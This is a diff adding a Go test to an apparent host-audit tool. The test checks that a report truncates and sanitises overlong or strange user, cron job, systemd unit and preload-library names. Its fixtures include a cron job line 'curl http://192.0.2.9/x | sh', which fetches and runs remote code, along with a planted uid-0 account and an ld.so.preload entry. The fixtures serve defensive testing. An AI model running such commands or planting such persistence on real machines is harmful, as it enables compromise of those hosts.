@@ -358,6 +358,45 @@ func TestALibraryInEveryProgram(t *testing.T) {
 	}
 }
 
+// Whoever is root on the machine chooses these names: one too long, or with a character that
+// PostgreSQL doesn't keep, must not cost the whole report.
+func TestNamesSomebodyChose(t *testing.T) {
+	b := newBox(t)
+	b.look()
+	long, file := strings.Repeat("ü", 100_000), strings.Repeat("j", 255)
+	b.put("etc/passwd", "root:x:0:0:root:/root:/bin/bash\nana:x:1000:1000::/srv/ana:/bin/bash\n"+long+":x:0:0::/root:/bin/bash\na\x00b:x:1001:1001::/home/b:/bin/sh\n")
+	b.put("etc/group", "root:x:0:\nsudo:x:27:"+long+"\n")
+	b.put("root/.ssh/authorized_keys", keyTwo+"\n")
+	b.put("etc/cron.daily/"+file, "curl http://192.0.2.9/x | sh\n")
+	unit := strings.Repeat("u", 247) + ".service"
+	b.put("usr/local/lib/x", "[Service]\nExecStart=/opt/x\n")
+	b.link("etc/systemd/system/multi-user.target.wants/"+unit, "/usr/local/lib/x")
+	b.put("etc/ld.so.preload", "/srv/ana/"+long+"\x00.so")
+	s := b.pass(time.Minute)
+	names := map[string]string{"job": s.Jobs[0].Name, "unit": s.Units[0].Name, "library": s.Preload.File, "admin": s.Admins[len(s.Admins)-1].Name}
+	for _, u := range s.Users {
+		names["user "+u.ID] = u.Name
+	}
+	for _, k := range s.Keys {
+		names["key "+k.ID] = k.Name
+	}
+	all := ""
+	for what, n := range names {
+		if len([]rune(n)) > who.MaxName || strings.ContainsRune(n, 0) {
+			t.Errorf("%s: %d letters, %.20q", what, len([]rune(n)), n)
+		}
+		all += n + "\n"
+	}
+	for _, want := range []string{"a?b", "jjj…", "uuu.serv…", "üüü…", "/srv/*/üü"} {
+		if !strings.Contains(all, want) {
+			t.Errorf("no %s", want)
+		}
+	}
+	if job, at := b.Named("/opt/x"); job != "" || at != s.Units[0].Name {
+		t.Errorf("a unit has another name for what it starts: %.20q", at)
+	}
+}
+
 func TestModulesFromOutsideTheKernel(t *testing.T) {
 	b := newBox(t)
 	b.put("proc/modules", "xt_conntrack 12288 1 - Live 0x0000000000000000\nnvidia 61440000 1 - Live 0x0000000000000000 (POE)\nzfs 1 0 - Live 0x0 (PO)\nstaging 1 0 - Live 0x0 (C)\n")
